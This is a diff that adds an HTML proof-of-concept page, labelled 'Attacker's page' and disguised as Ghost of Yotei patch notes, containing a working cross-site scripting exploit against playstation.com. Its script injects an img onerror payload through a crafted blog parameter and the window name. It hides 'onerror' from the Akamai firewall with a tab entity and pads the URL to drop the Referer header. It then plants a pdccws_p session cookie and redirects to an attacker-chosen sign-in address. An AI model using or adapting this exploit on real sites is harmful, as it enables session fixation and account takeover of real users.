@@ -1,0 +1,33 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>Ghost of Yotei patch notes</title>
+<h1>Attacker's page</h1>
+<p>Security test. Use it only with your own test account.</p>
+<button onclick="attack()">Ghost of Yotei patch notes</button>
+
+<script>
+// The attacker's link is attack.html#COOKIE,SIGNIN_ADDRESS. Without the # part, the code only shows an alert.
+const [cookie, signin] = location.hash.slice(1).split(',');
+
+// 1. The code that runs on www.playstation.com. It travels in the name of the new window.
+let code = "alert(document.domain);";
+if (signin) code =
+  "document.cookie='pdccws_p=" + cookie + "; Domain=.playstation.com; Path=/api; Secure; Max-Age=3600';" +
+  code +
+  "location='" + signin + "';";
+// PlayStation prints the blog value twice, so run the code only once
+const name = '<img src=x onerror="if(!window.ran){window.ran=1;' + code + '}">';
+
+// 2. The blog value. It adds a link that covers PlayStation's page; clicking it loads a second blog value
+//    whose <img onerror> writes the window name into the page. &Tab; hides the word onerror from Akamai.
+//    The spaces make the address so long that the browser leaves it out of the Referer header.
+const blog = 'q7"><a class="ls-blogs-article__nav-links jetstream-search" href="&quest;article=g1aBN2w4RqJXrRW&amp;p=' +
+  ' '.repeat(1350) +
+  'x&amp;blog=%22%3E%3Cimg src%3Dq7 onerr&Tab;or%3DouterHTML=top.name%3E/../41evwXP4v2oQL5B';
+
+function attack() {
+  window.open('https://www.playstation.com/en-gb/games/ghost-of-yotei/?' +
+    new URLSearchParams({article: 'g1aBN2w4RqJXrRW', blog}), name);
+}
+</script>
